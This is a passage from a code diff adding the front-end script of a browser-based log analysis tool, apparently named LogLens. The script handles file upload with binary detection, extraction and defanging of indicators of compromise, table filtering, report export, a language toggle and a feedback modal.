+        if (v < 0x20 && v !== 0x09 && v !== 0x0A && v !== 0x0D) ctrl++;
+      }
+      if (bytes.length > 0 && ctrl / bytes.length > 0.1) {
+        return { isBinary: true, encoding: "utf-8", hint: "non-text control bytes" };
+      }
+      return { isBinary: false, encoding: "utf-8", hint: "" };
+    }
+
+    async function loadFile(file) {
+      if (!file) return;
+      const warn = document.getElementById("warnBox");
+      const fi = document.getElementById("fileInput");
+      const extRx = /\.(docx?|xlsx?|pptx?|odt|ods|odp|rtf|exe|dll|so|dylib|zip|rar|7z|tar|gz|bz2|xz|png|jpe?g|gif|webp|bmp|ico|pdf|pcap|pcapng|evtx|mp3|mp4|mov|avi|mkv|sqlite|db|bin|iso|dmg|apk|jar|class|wasm|woff2?|ttf|otf)$/i;
+      if (extRx.test(file.name)) {
+        warn.textContent = I18N[currentLang].errBinaryExt.replace("{name}", file.name);
+        warn.classList.remove("hidden");
+        if (fi) fi.value = "";
+        return;
+      }
+      let encoding = "utf-8";
+      try {
+        const headBuf = await file.slice(0, 512).arrayBuffer();
+        const sig = detectBinarySignature(new Uint8Array(headBuf));
+        if (sig.isBinary) {
+          warn.textContent = I18N[currentLang].errBinaryMagic
+            .replace("{name}", file.name)
+            .replace("{hint}", sig.hint);
+          warn.classList.remove("hidden");
+          if (fi) fi.value = "";
+          return;
+        }
+        encoding = sig.encoding;
+      } catch { /* fallback to plain read if slice fails */ }
+
+      const reader = new FileReader();
+      reader.onload = ev => {
+        document.getElementById("logInput").value = String(ev.target.result || "");
+        if (fi) fi.value = "";
+        updateInputStats();
+        trackEvent("file-upload");
+        runAnalysis();
+      };
+      reader.readAsText(file, encoding);
+    }
+
+    document.addEventListener("DOMContentLoaded", () => {
+      initAnalytics();
+      updateLocalStat();
+
+      document.getElementById("langToggle").onclick = () => {
+        currentLang = currentLang === "en" ? "tr" : "en";
+        applyLanguage();
+      };
+
+      const dz = document.getElementById("dropzone");
+      const fi = document.getElementById("fileInput");
+      dz.onclick = () => fi.click();
+      dz.onkeydown = e => { if (e.key === "Enter" || e.key === " ") { e.preventDefault(); fi.click(); } };
+      fi.onchange = () => loadFile(fi.files[0]);
+      ["dragenter", "dragover"].forEach(evt => dz.addEventListener(evt, e => { e.preventDefault(); dz.classList.add("drag"); }));
+      ["dragleave", "drop"].forEach(evt => dz.addEventListener(evt, e => { e.preventDefault(); dz.classList.remove("drag"); }));
+      dz.addEventListener("drop", e => loadFile(e.dataTransfer.files[0]));
+
+      document.querySelectorAll("[data-sample]").forEach(btn => {
+        btn.onclick = () => {
+          document.getElementById("logInput").value = SAMPLES[btn.dataset.sample];
+          updateInputStats();
+          trackEvent("sample-" + btn.dataset.sample);
+          runAnalysis();
+        };
+      });
+
+      document.getElementById("logInput").addEventListener("input", updateInputStats);
+      document.getElementById("analyzeBtn").onclick = runAnalysis;
+      document.getElementById("clearBtn").onclick = () => {
+        document.getElementById("logInput").value = "";
+        updateInputStats();
+        document.getElementById("resultsSection").classList.add("hidden");
+        document.getElementById("warnBox").classList.add("hidden");
+        lastResult = null;
+      };
+
+      document.querySelectorAll(".tabs button").forEach(btn => {
+        btn.onclick = () => switchTab(btn.dataset.tab);
+      });
+
+      document.getElementById("toggleDefangBtn").onclick = () => {
+        defangOn = !defangOn;
+        document.getElementById("toggleDefangBtn").textContent = defangOn ? I18N[currentLang].defangBtn : I18N[currentLang].defangOff;
+        if (lastResult) renderAll(lastResult);
+      };
+
+      document.getElementById("exportCsvBtn").onclick = exportCsv;
+      document.getElementById("exportJsonBtn").onclick = exportJson;
+      document.getElementById("exportReportBtn").onclick = exportHtmlReport;
+
+      document.getElementById("copyAllIocsBtn").onclick = () => {
+        if (!lastResult) return;
+        const lines = [];
+        for (const [k, arr] of Object.entries(lastResult.iocs)) {
+          if (arr.length) {
+            lines.push(`=== ${k.toUpperCase()} (${arr.length}) ===`);
+            lines.push(...arr.map(defang));
+            lines.push("");
+          }
+        }
+        copyText(lines.join("\n"));
+        trackEvent("copy-all-iocs");
+      };
+
+      ["sevFilter", "catFilter", "searchFilter"].forEach(id => {
+        document.getElementById(id).addEventListener("input", () => { currentPage = 1; renderEventsTable(); });
+        document.getElementById(id).addEventListener("change", () => { currentPage = 1; renderEventsTable(); });
+      });
+      document.getElementById("prevPageBtn").onclick = () => { if (currentPage > 1) { currentPage--; renderEventsTable(); } };
+      document.getElementById("nextPageBtn").onclick = () => { currentPage++; renderEventsTable(); };
+
+      // Feedback Modal
+      const modal = document.getElementById("feedbackModal");
+      const openModal = () => { modal.classList.remove("hidden"); trackEvent("open-pro-modal"); };
+      const closeModal = () => modal.classList.add("hidden");
+      document.getElementById("proBtn").onclick = openModal;
+      document.getElementById("proBannerBtn").onclick = openModal;
+      document.getElementById("closeModalBtn").onclick = closeModal;
+      document.getElementById("cancelModalBtn").onclick = closeModal;
+      modal.onclick = e => { if (e.target === modal) closeModal(); };
+      document.getElementById("submitVoteBtn").onclick = () => {
+        const picked = [...modal.querySelectorAll("input:checked")].map(i => i.value);
+        picked.forEach(v => trackEvent("vote-" + v));
+        if (!picked.length) trackEvent("vote-none");
+        try { localStorage.setItem("loglens_votes", JSON.stringify(picked)); } catch {}
+        closeModal();
+        showToast(I18N[currentLang].voteThanks);
+      };
+    });
+  </script>
+</body>
+</html>
